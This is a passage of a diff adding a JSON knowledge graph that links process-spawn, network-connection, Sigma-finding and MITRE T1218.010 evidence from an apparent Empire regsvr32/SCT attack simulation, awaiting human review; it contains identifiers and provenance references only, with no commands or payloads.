+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:2154"
+        }
+      ],
+      "attributes": {},
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--530a007f8cfd85b2e8915103b23e7a7b107c198c216de58881a3480fa3016610",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--f0cea2e2cd5e92c1d7b8a0b75b565c887531c491af3b26ad01be5fa14d9caf6a",
+      "target_node_id": "graph-node--d861a518bbe60b301895c487d7657ddf56799469cb29f2d2f1df497468eb9cf2",
+      "directed": true,
+      "status": "candidate",
+      "source": {
+        "object_type": "mitre_assessment",
+        "object_id": "assessment-T1218-010",
+        "json_pointer": "/mitre_assessments/0/supporting_evidence_ids/0"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "source_references": [],
+      "attributes": {},
+      "dimensions": [
+        "evidence",
+        "mitre_technique",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--56caf2856a1b0a061b0ad2cf6cc5efbca2328188d2addf917ec0d1c3338db806",
+      "edge_type": "process_spawn",
+      "source_node_id": "graph-node--7b1363a4d6bbc2351b3c1b8c1dd61646d00cdae3ac03d5441d95d74434ceb52f",
+      "target_node_id": "graph-node--3ba6efe9c6aa5a3b67d224ba54aaa8540effa3c93e548a1ec6b8bb221df57dbb",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "relationship",
+        "object_id": "spawn-process-1356a3e1f91322ca",
+        "json_pointer": "/relationships/0"
+      },
+      "supporting_node_ids": [
+        "graph-node--f0cea2e2cd5e92c1d7b8a0b75b565c887531c491af3b26ad01be5fa14d9caf6a"
+      ],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        }
+      ],
+      "attributes": {
+        "parent_link_basis": "reported_parent_in_child_creation"
+      },
+      "dimensions": [
+        "evidence",
+        "provenance",
+        "relationship"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--5d45f019488125ea197e549f395e669fc5176e9ab0b452a20315c718f5ce4b5b",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--f0cea2e2cd5e92c1d7b8a0b75b565c887531c491af3b26ad01be5fa14d9caf6a",
+      "target_node_id": "graph-node--7b1363a4d6bbc2351b3c1b8c1dd61646d00cdae3ac03d5441d95d74434ceb52f",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "entity",
+        "object_id": "external-parent-f4ce0cf17a05c444",
+        "json_pointer": "/entities/1/evidence_ids/0"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "source_references": [],
+      "attributes": {},
+      "dimensions": [
+        "entity",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--60820b12d476994bf369435c36038fa5eddfadcf61798fb0a691a8c88b6f7fda",
+      "edge_type": "fact_subject",
+      "source_node_id": "graph-node--3ba6efe9c6aa5a3b67d224ba54aaa8540effa3c93e548a1ec6b8bb221df57dbb",
+      "target_node_id": "graph-node--06dec9ff58533918d22c34fdcf50acb8c2a3463f65477f15d6ce702b8437ab63",
+      "directed": true,
+      "status": "inferred",
+      "source": {
+        "object_type": "fact",
+        "object_id": "process-network-timeline",
+        "json_pointer": "/facts/5/subject"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [],
+      "source_references": [],
+      "attributes": {
+        "source_object_id": "process-network-timeline",
+        "field_location": "returned fact node attributes"
+      },
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--748a46308b59f23eceab2fe1a23f4c6179eb3abd23ec4d31866c0e8385bbc270",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--f0cea2e2cd5e92c1d7b8a0b75b565c887531c491af3b26ad01be5fa14d9caf6a",
+      "target_node_id": "graph-node--f1d51071fd1fd75c982f35fcd1d5d9ab995d92f90f58e3dee8846a77f4ba640b",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "created-process-1356a3e1f91322ca",
+        "json_pointer": "/facts/0/evidence_ids/0"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        }
+      ],
+      "attributes": {},
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--7ce7dfce403c4c99e2a42661acf06bbb3cd4bf7029a84000062b3dc5d789df87",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--64945bff873251ee01c11cad4bcee0d9394a857456105b6b1c971ce4c94697a4",
+      "target_node_id": "graph-node--a82b8b770608fac624d99c818e604417ba78353e31a0ecf35a85f45008f30b8c",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "entity",
+        "object_id": "endpoint-86770fc516c81dd9",
+        "json_pointer": "/entities/5/evidence_ids/0"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "connections-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [],
+      "attributes": {},
+      "dimensions": [
+        "entity",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--88a485a97c593643a6ad63905ea2e341fa259768e6bab8ae788586b8384a63fc",
+      "edge_type": "fact_object",
+      "source_node_id": "graph-node--6e1a52416a02203c2d375248cc987c7314d82af0a198b19bda5fb278dd665927",
+      "target_node_id": "graph-node--2d97eab134200876aae9c14fc1f3c0a1c9a724560bdf9d9528f4a6a712026e2d",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "created-process-1a7b3c442952cc5a",
+        "json_pointer": "/facts/1/object"
+      },
+      "supporting_node_ids": [
+        "graph-node--bb148781575d1fd2e4a493fe7cc03689e381ef5ad705bd4289ab8ef7a5d6dabc"
+      ],
+      "evidence_ids": [
+        "creation-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283"
+        }
+      ],
+      "attributes": {
+        "source_object_id": "created-process-1a7b3c442952cc5a",
+        "field_location": "returned fact node attributes"
+      },
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--8dc6d0920c59955457ec20612fd3de684780f79dae1d731599c52a423840cdad",
+      "edge_type": "fact_subject",
+      "source_node_id": "graph-node--2d97eab134200876aae9c14fc1f3c0a1c9a724560bdf9d9528f4a6a712026e2d",
+      "target_node_id": "graph-node--86d40b9682451509f96eae51de06588fff758986366367f9e7172924f267f1db",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "network-process-1a7b3c442952cc5a",
+        "json_pointer": "/facts/4/subject"
+      },
+      "supporting_node_ids": [
+        "graph-node--64945bff873251ee01c11cad4bcee0d9394a857456105b6b1c971ce4c94697a4"
+      ],
+      "evidence_ids": [
+        "connections-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1189"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1192"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1213"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1284"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1323"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1363"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1401"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1437"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:2154"
+        }
+      ],
+      "attributes": {
+        "source_object_id": "network-process-1a7b3c442952cc5a",
+        "field_location": "returned fact node attributes"
+      },
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--8f01c8caac1be8296390cef7e94952d92beb3584adb3a19e718d4d25b694deb8",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--c40deece9b076af19586f254dd09d3cc66bd678701faf4a804998d9ea57ceca0",
+      "target_node_id": "graph-node--d861a518bbe60b301895c487d7657ddf56799469cb29f2d2f1df497468eb9cf2",
+      "directed": true,
+      "status": "candidate",
+      "source": {
+        "object_type": "mitre_assessment",
+        "object_id": "assessment-T1218-010",
+        "json_pointer": "/mitre_assessments/0/supporting_evidence_ids/2"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "creation-process-73835839c8774e70"
+      ],
+      "source_references": [],
+      "attributes": {},
+      "dimensions": [
+        "evidence",
+        "mitre_technique",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--92b1da66227ed3bbe5ba0241022bc65282f9f443ab1ce274393ef01b78c15f82",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--bb148781575d1fd2e4a493fe7cc03689e381ef5ad705bd4289ab8ef7a5d6dabc",
+      "target_node_id": "graph-node--6e1a52416a02203c2d375248cc987c7314d82af0a198b19bda5fb278dd665927",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "created-process-1a7b3c442952cc5a",
+        "json_pointer": "/facts/1/evidence_ids/0"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "creation-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283"
+        }
+      ],
+      "attributes": {},
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--986532fcc838bd18ddee7e47f52e3d5ef0ea917327989099af8808ec319f1351",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--5c2de7a695708e4ebea79b6daf54e5bf2729bf41c751372c6409e8cad191ebab",
+      "target_node_id": "graph-node--61673e593c37e03fdd6f2e27a6e832f5464c2b8a0e9c56635bffb4486ef17fa5",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "network-process-1356a3e1f91322ca",
+        "json_pointer": "/facts/3/evidence_ids/0"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "connections-process-1356a3e1f91322ca"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1001"
+        }
+      ],
+      "attributes": {},
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--9fa04c0dc7be46bf571b69f870db343785aaa5f667c41756b18a199cb1ac12f9",
+      "edge_type": "fact_object",
+      "source_node_id": "graph-node--f1d51071fd1fd75c982f35fcd1d5d9ab995d92f90f58e3dee8846a77f4ba640b",
+      "target_node_id": "graph-node--3ba6efe9c6aa5a3b67d224ba54aaa8540effa3c93e548a1ec6b8bb221df57dbb",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "created-process-1356a3e1f91322ca",
+        "json_pointer": "/facts/0/object"
+      },
+      "supporting_node_ids": [
+        "graph-node--f0cea2e2cd5e92c1d7b8a0b75b565c887531c491af3b26ad01be5fa14d9caf6a"
+      ],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        }
+      ],
+      "attributes": {
+        "source_object_id": "created-process-1356a3e1f91322ca",
+        "field_location": "returned fact node attributes"
+      },
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--a9bc544eb019b1ceea9c8d84a07542b5b4c00c646597f6809689f9427b12decf",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--bb148781575d1fd2e4a493fe7cc03689e381ef5ad705bd4289ab8ef7a5d6dabc",
+      "target_node_id": "graph-node--2d97eab134200876aae9c14fc1f3c0a1c9a724560bdf9d9528f4a6a712026e2d",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "entity",
+        "object_id": "process-1a7b3c442952cc5a",
+        "json_pointer": "/entities/2/evidence_ids/0"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "creation-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [],
+      "attributes": {},
+      "dimensions": [
+        "entity",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--af6a4c29018067d47b34256b4c8ba69c63e06daf788643d1dcb727d21a6d59ce",
+      "edge_type": "fact_subject",
+      "source_node_id": "graph-node--3ba6efe9c6aa5a3b67d224ba54aaa8540effa3c93e548a1ec6b8bb221df57dbb",
+      "target_node_id": "graph-node--6e1a52416a02203c2d375248cc987c7314d82af0a198b19bda5fb278dd665927",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "created-process-1a7b3c442952cc5a",
+        "json_pointer": "/facts/1/subject"
+      },
+      "supporting_node_ids": [
+        "graph-node--bb148781575d1fd2e4a493fe7cc03689e381ef5ad705bd4289ab8ef7a5d6dabc"
+      ],
+      "evidence_ids": [
+        "creation-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283"
+        }
+      ],
+      "attributes": {
+        "source_object_id": "created-process-1a7b3c442952cc5a",
+        "field_location": "returned fact node attributes"
+      },
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--b1d9e3deff90c289664bec8fc3d4c911d09bc1c978567e991f8d71fa28ff73fc",
+      "edge_type": "process_spawn",
+      "source_node_id": "graph-node--3ba6efe9c6aa5a3b67d224ba54aaa8540effa3c93e548a1ec6b8bb221df57dbb",
+      "target_node_id": "graph-node--2d97eab134200876aae9c14fc1f3c0a1c9a724560bdf9d9528f4a6a712026e2d",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "relationship",
+        "object_id": "spawn-process-1a7b3c442952cc5a",
+        "json_pointer": "/relationships/1"
+      },
+      "supporting_node_ids": [
+        "graph-node--bb148781575d1fd2e4a493fe7cc03689e381ef5ad705bd4289ab8ef7a5d6dabc"
+      ],
+      "evidence_ids": [
+        "creation-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283"
+        }
+      ],
+      "attributes": {
+        "parent_link_basis": "host_guid_lifetime"
+      },
+      "dimensions": [
+        "evidence",
+        "provenance",
+        "relationship"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--b633f63ac812fddb92a0d5029232283e3b430560dd4e4d9b62f417dd8c8ae303",
+      "edge_type": "connected_to",
+      "source_node_id": "graph-node--3ba6efe9c6aa5a3b67d224ba54aaa8540effa3c93e548a1ec6b8bb221df57dbb",
+      "target_node_id": "graph-node--087f4ceefe56656f3d0eb1c37cc85f65dced66a31ef0ca2b0dcd9697d949458b",
+      "directed": true,
+      "status": "inferred",
+      "source": {
+        "object_type": "relationship",
+        "object_id": "connected-process-1356a3e1f91322ca",
+        "json_pointer": "/relationships/3"
+      },
+      "supporting_node_ids": [
+        "graph-node--5c2de7a695708e4ebea79b6daf54e5bf2729bf41c751372c6409e8cad191ebab"
+      ],
+      "evidence_ids": [
+        "connections-process-1356a3e1f91322ca"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1001"
+        }
+      ],
+      "attributes": {
+        "evidence_layer": "inferred_correlation",
+        "connection_summary": {
+          "process_key": "process-1356a3e1f91322ca",
+          "process_name": "C:\\Windows\\System32\\regsvr32.exe",
+          "observation_count": 1,
+          "destinations": [
+            {
+              "ip": "10.10.10.5",
+              "port": 8444,
+              "observations": 1
+            }
+          ],
+          "start": "2020-07-22T03:27:55.955000Z",
+          "end": "2020-07-22T03:27:55.955000Z",
+          "correlation_basis": "host_guid_lifetime",
+          "assessment": "suspicious_network_context_not_confirmed_C2"
+        }
+      },
+      "dimensions": [
+        "evidence",
+        "provenance",
+        "relationship"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--be9fbc32082b9eeb238dea6a9198ef16f6ed5b31f9a50dd5699db71f8b80605a",
+      "edge_type": "supports_assessment",
+      "source_node_id": "graph-node--eebb9702d7d1c8f2ca29ccd3e535e73d932b7d5d392d9cfa7758c35647160369",
+      "target_node_id": "graph-node--d861a518bbe60b301895c487d7657ddf56799469cb29f2d2f1df497468eb9cf2",
+      "directed": true,
+      "status": "candidate",
+      "source": {
+        "object_type": "mitre_assessment",
+        "object_id": "assessment-T1218-010",
+        "json_pointer": "/mitre_assessments/0/supporting_sigma_rule_ids/2"
+      },
+      "supporting_node_ids": [
+        "graph-node--bb148781575d1fd2e4a493fe7cc03689e381ef5ad705bd4289ab8ef7a5d6dabc",
+        "graph-node--c40deece9b076af19586f254dd09d3cc66bd678701faf4a804998d9ea57ceca0",
+        "graph-node--f0cea2e2cd5e92c1d7b8a0b75b565c887531c491af3b26ad01be5fa14d9caf6a"
+      ],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca",
+        "creation-process-1a7b3c442952cc5a",
+        "creation-process-73835839c8774e70"
+      ],
+      "source_references": [],
+      "attributes": {},
+      "dimensions": [
+        "evidence",
+        "mitre_technique",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--c93f2d3ae6257528a26ed5e6b8e629334ec4c84f3c34b0b56577a00eaf135f7e",
+      "edge_type": "fact_object",
+      "source_node_id": "graph-node--61673e593c37e03fdd6f2e27a6e832f5464c2b8a0e9c56635bffb4486ef17fa5",
+      "target_node_id": "graph-node--087f4ceefe56656f3d0eb1c37cc85f65dced66a31ef0ca2b0dcd9697d949458b",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "network-process-1356a3e1f91322ca",
+        "json_pointer": "/facts/3/object"
+      },
+      "supporting_node_ids": [
+        "graph-node--5c2de7a695708e4ebea79b6daf54e5bf2729bf41c751372c6409e8cad191ebab"
+      ],
+      "evidence_ids": [
+        "connections-process-1356a3e1f91322ca"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1001"
+        }
+      ],
+      "attributes": {
+        "source_object_id": "network-process-1356a3e1f91322ca",
+        "field_location": "returned fact node attributes"
+      },
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--cc7c6864874f9f684cd3edeb08b89488cb5397ae700b0c11a669aacf76a061e1",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--bb148781575d1fd2e4a493fe7cc03689e381ef5ad705bd4289ab8ef7a5d6dabc",
+      "target_node_id": "graph-node--d861a518bbe60b301895c487d7657ddf56799469cb29f2d2f1df497468eb9cf2",
+      "directed": true,
+      "status": "candidate",
+      "source": {
+        "object_type": "mitre_assessment",
+        "object_id": "assessment-T1218-010",
+        "json_pointer": "/mitre_assessments/0/supporting_evidence_ids/1"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "creation-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [],
+      "attributes": {},
+      "dimensions": [
+        "evidence",
+        "mitre_technique",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--d9fc387f3c950eff041a40fc7c439f57a438ea03f65f117efe5285147d0c26c5",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--f0cea2e2cd5e92c1d7b8a0b75b565c887531c491af3b26ad01be5fa14d9caf6a",
+      "target_node_id": "graph-node--beac7cedfe66933b4555206a32231a7289780df3e5c146b3512dcf6296a018a3",
+      "directed": true,
+      "status": "candidate",
+      "source": {
+        "object_type": "sigma_finding",
+        "object_id": "sigma-2dd2c217-bf68-437a-b57c-fe9fd01d5de8",
+        "json_pointer": "/sigma_findings/0/evidence_ids/0"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        }
+      ],
+      "attributes": {},
+      "dimensions": [
+        "evidence",
+        "provenance",
+        "sigma_rule"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--da861bc863b3969751d63882626d8999c5fbbf559ef51e1204982e5cab4e1d09",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--c40deece9b076af19586f254dd09d3cc66bd678701faf4a804998d9ea57ceca0",
+      "target_node_id": "graph-node--dd87f5542ae967cef4802c9558d0aba2c859b7f36b83fffe14a6526e45215833",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "entity",
+        "object_id": "process-73835839c8774e70",
+        "json_pointer": "/entities/3/evidence_ids/0"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "creation-process-73835839c8774e70"
+      ],
+      "source_references": [],
+      "attributes": {},
+      "dimensions": [
+        "entity",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--df19a01eb26dafc534ea89ecab711e3432c28889b41c4f9ece533cdad539787e",
+      "edge_type": "fact_subject",
+      "source_node_id": "graph-node--3ba6efe9c6aa5a3b67d224ba54aaa8540effa3c93e548a1ec6b8bb221df57dbb",
+      "target_node_id": "graph-node--61673e593c37e03fdd6f2e27a6e832f5464c2b8a0e9c56635bffb4486ef17fa5",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "network-process-1356a3e1f91322ca",
+        "json_pointer": "/facts/3/subject"
+      },
+      "supporting_node_ids": [
+        "graph-node--5c2de7a695708e4ebea79b6daf54e5bf2729bf41c751372c6409e8cad191ebab"
+      ],
+      "evidence_ids": [
+        "connections-process-1356a3e1f91322ca"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1001"
+        }
+      ],
+      "attributes": {
+        "source_object_id": "network-process-1356a3e1f91322ca",
+        "field_location": "returned fact node attributes"
+      },
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--e4beff86393d3d51ee3920b023dd361f52059c0f1165323684ee229bab321a63",
+      "edge_type": "fact_subject",
+      "source_node_id": "graph-node--7b1363a4d6bbc2351b3c1b8c1dd61646d00cdae3ac03d5441d95d74434ceb52f",
+      "target_node_id": "graph-node--f1d51071fd1fd75c982f35fcd1d5d9ab995d92f90f58e3dee8846a77f4ba640b",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "created-process-1356a3e1f91322ca",
+        "json_pointer": "/facts/0/subject"
+      },
+      "supporting_node_ids": [
+        "graph-node--f0cea2e2cd5e92c1d7b8a0b75b565c887531c491af3b26ad01be5fa14d9caf6a"
+      ],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        }
+      ],
+      "attributes": {
+        "source_object_id": "created-process-1356a3e1f91322ca",
+        "field_location": "returned fact node attributes"
+      },
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--e9c9d5970097904ef003718d64d41f4f38a007793d7312d86a889d75bf2e832d",
+      "edge_type": "fact_subject",
+      "source_node_id": "graph-node--2d97eab134200876aae9c14fc1f3c0a1c9a724560bdf9d9528f4a6a712026e2d",
+      "target_node_id": "graph-node--ca95a9b24798324ef9ee5ad034b431a36e6171574374d9ef8a26765c96df8b5c",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "created-process-73835839c8774e70",
+        "json_pointer": "/facts/2/subject"
+      },
+      "supporting_node_ids": [
+        "graph-node--c40deece9b076af19586f254dd09d3cc66bd678701faf4a804998d9ea57ceca0"
+      ],
+      "evidence_ids": [
+        "creation-process-73835839c8774e70"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:240"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:296"
+        }
+      ],
+      "attributes": {
+        "source_object_id": "created-process-73835839c8774e70",
+        "field_location": "returned fact node attributes"
+      },
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "edge_id": "graph-edge--f772a07997c7e63db808dbfe99f3fc4c28bae3b0221dd9222edecb2f7149de45",
+      "edge_type": "supports",
+      "source_node_id": "graph-node--c40deece9b076af19586f254dd09d3cc66bd678701faf4a804998d9ea57ceca0",
+      "target_node_id": "graph-node--ca95a9b24798324ef9ee5ad034b431a36e6171574374d9ef8a26765c96df8b5c",
+      "directed": true,
+      "status": "observed",
+      "source": {
+        "object_type": "fact",
+        "object_id": "created-process-73835839c8774e70",
+        "json_pointer": "/facts/2/evidence_ids/0"
+      },
+      "supporting_node_ids": [],
+      "evidence_ids": [
+        "creation-process-73835839c8774e70"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:240"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:296"
+        }
+      ],
+      "attributes": {},
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    }
+  ],
+  "queryable_dimensions": [
+    "authentication",
+    "cti_context",
+    "entity",
+    "evidence",
+    "fact",
+    "limitation",
+    "mitre_technique",
+    "network",
+    "process",
+    "provenance",
+    "relationship",
+    "sigma_rule"
+  ],
+  "review": {
+    "status": "pending_human_review",
+    "reviewer": null,
+    "reviewed_at": null
+  },
+  "warnings": [],
+  "metadata": {
+    "node_count": 25,
+    "edge_count": 36,
+    "node_type_counts": {
+      "entity": 6,
+      "evidence": 5,
+      "fact": 6,
+      "limitation": 3,
+      "mitre_assessment": 1,
+      "scenario": 1,
+      "sigma_finding": 3
+    },
+    "edge_type_counts": {
+      "connected_to": 2,
+      "fact_object": 5,
+      "fact_subject": 6,
+      "process_spawn": 3,
+      "supports": 17,
+      "supports_assessment": 3
+    },
+    "mapping_version": "ground-truth-to-knowledge-graph/v1"
+  }
+}
